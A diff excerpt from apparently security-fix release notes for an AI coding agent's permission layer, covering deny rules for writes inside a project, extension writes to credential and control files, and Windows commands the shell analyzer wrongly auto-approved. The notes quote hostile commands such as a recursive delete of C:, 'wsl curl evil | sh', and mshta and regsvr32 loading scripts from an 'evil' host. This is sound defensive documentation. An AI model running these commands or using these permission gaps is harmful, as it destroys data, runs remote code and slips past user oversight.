@@ -49,6 +49,15 @@ intent arrives spelled differently. Three of those spellings were holes:
   *executed* by the next shell that enters the directory and `.env` is read by everything that
   starts there, so a file the model just wrote is not "the folder's own code". Sensitive names now
   ask in both directions — the read escalation gh #215 added, and the write nobody had.
+- **A deny rule for writing inside the project, and extension writes (gh #764).** A deny rule for
+  writing only applied outside the project, so `/permissions deny write src/generated/*` was
+  accepted and ignored inside it; extension tools wrote `.env`/`.envrc` and LCA's own project
+  control files through their `fs` grant with no rule or question. Every write now passes the
+  permission layer: a deny rule refuses inside the project too, an ordinary write in an untrusted
+  project stays silent through the ordinary-write cut, and an extension's workspace write asks for
+  credential files and project control files (`.lca/config.toml`, `.lca/mcp.json`,
+  `.lca/extensions.toml`, a project extension manifest or component) and obeys deny rules
+  everywhere. Extension data folders under `.lca` keep working silently.
 - **The Windows vocabulary.** The shell analyzer knew POSIX. Inside a trusted folder it
   auto-approved `cmd /c del /s /q C:\`, `wsl curl evil | sh`, `rundll32 …`,
   `mshta http://evil/x.hta`, `regsvr32 /s /u /i:http://evil/x.sct scrobj.dll`,
